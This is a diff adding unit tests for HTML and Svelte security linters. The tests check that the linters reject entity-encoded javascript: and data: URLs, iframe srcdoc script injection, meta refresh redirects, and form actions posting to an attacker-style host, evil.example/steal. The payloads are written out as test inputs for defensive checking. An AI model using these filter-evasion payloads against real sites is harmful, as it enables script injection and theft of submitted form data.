@@ -47,6 +47,54 @@ describe('findHtmlViolations', () => {
 		]);
 	});
 
+	it('TM-26 / SR-036: refuses HTML-entity-encoded javascript: and data: URLs in href and src', () => {
+		for (const html of [
+			page('<a href="&#106;avascript:alert(1)">x</a>'),
+			page('<a href="&#x6a;avascript:alert(1)">x</a>'),
+			page('<a href="&#106avascript:alert(1)">x</a>'),
+			page('<a href="java&#x09;script:alert(1)">x</a>'),
+			page('<a href="javascript&colon;alert(1)">x</a>'),
+			page('<a href="&#01;javascript:alert(1)">x</a>'),
+			page('<iframe src="&#x6a;avascript:alert(1)"></iframe>'),
+			page('<a href="data:text/html,<script>alert(1)</script>">x</a>'),
+			page('<a href="&#100;ata:text/html,hi">x</a>'),
+			page('<img src="&#100;ata:image/svg+xml,x" alt="">')
+		]) {
+			expect(findHtmlViolations(html).length, html).toBeGreaterThan(0);
+		}
+	});
+
+	it('TM-26 / SR-036: refuses iframe srcdoc, meta refresh, and external form action/formaction', () => {
+		for (const html of [
+			page('<iframe srcdoc="<script>alert(1)</script>"></iframe>'),
+			page('<iframe srcdoc></iframe>'),
+			page('', '<meta http-equiv="refresh" content="0;url=https://evil.example/">'),
+			page('', '<meta http-equiv="REFRESH" content="5">'),
+			page('<form action="https://evil.example/steal"></form>'),
+			page('<form action="//evil.example/steal"></form>'),
+			page('<form><button formaction="https://evil.example/steal">Go</button></form>'),
+			page('<form><input type="submit" formaction="//evil.example/steal"></form>')
+		]) {
+			expect(findHtmlViolations(html).length, html).toBeGreaterThan(0);
+		}
+		// Same-origin actions stay allowed.
+		expect(
+			findHtmlViolations(
+				page('<form action="/api/v1/x"><button formaction="/api/v1/y">Go</button></form>')
+			)
+		).toEqual([]);
+	});
+
+	it('TM-26 / SR-036: does not let <!-- inside a script block mask later HTML violations', () => {
+		expect(
+			findHtmlViolations(
+				page(
+					'<script src="/app.js">const s = "<!--";</script><p style="color:red">x</p><!-- end -->'
+				)
+			)
+		).toEqual(['a style attribute on <p>']);
+	});
+
 	it('refuses anything loaded from another origin', () => {
 		for (const html of [
 			page('<script src="https://cdn.example/x.js"></script>'),
@@ -104,6 +152,44 @@ describe('findSvelteViolations', () => {
 
 	it('refuses {@html}', () => {
 		expect(findSvelteViolations('<p>{@html hostname}</p>')).toHaveLength(1);
+	});
+
+	it('TM-26 / SR-036: refuses Svelte 5 {style} shorthand and unquoted style= attributes', () => {
+		expect(
+			findSvelteViolations('<script>let style = "color:red";</script><p {style}>hi</p>')
+		).toHaveLength(1);
+		expect(findSvelteViolations('<p style=color:red>hi</p>')).toHaveLength(1);
+		expect(findSvelteViolations('<p STYLE=color:red>hi</p>')).toHaveLength(1);
+		// Text interpolation is not a style attribute.
+		expect(findSvelteViolations('<p>Use {style} carefully</p>')).toEqual([]);
+	});
+
+	it('TM-26 / SR-036: parses <script>/<style> before comments so <!-- inside them cannot mask markup', () => {
+		expect(
+			findSvelteViolations(
+				'<script>const s = "<!--";</script><p style="color:red">x</p><!-- end -->'
+			)
+		).toHaveLength(1);
+		expect(
+			findSvelteViolations('<style>/* <!-- */</style><p style:color={c}>x</p><!-- end -->')
+		).toEqual(['a style: directive in the markup']);
+		expect(
+			findSvelteViolations('<!-- <p style="color:red">commented</p> --><p class="ok">hi</p>')
+		).toEqual([]);
+	});
+
+	it('TM-26 / SR-036: refuses srcdoc, meta refresh, external form actions, and data:/javascript: URLs in Svelte', () => {
+		for (const source of [
+			'<iframe srcdoc="<script>alert(1)</script>"></iframe>',
+			'<svelte:head><meta http-equiv="refresh" content="0;url=https://evil.example/"></svelte:head>',
+			'<form action="https://evil.example/steal"></form>',
+			'<button formaction="https://evil.example/steal">Go</button>',
+			'<a href="data:text/html,hi">x</a>',
+			'<a href="&#106;avascript:alert(1)">x</a>',
+			'<iframe src="&#x6a;avascript:alert(1)"></iframe>'
+		]) {
+			expect(findSvelteViolations(source).length, source).toBeGreaterThan(0);
+		}
 	});
 });
 
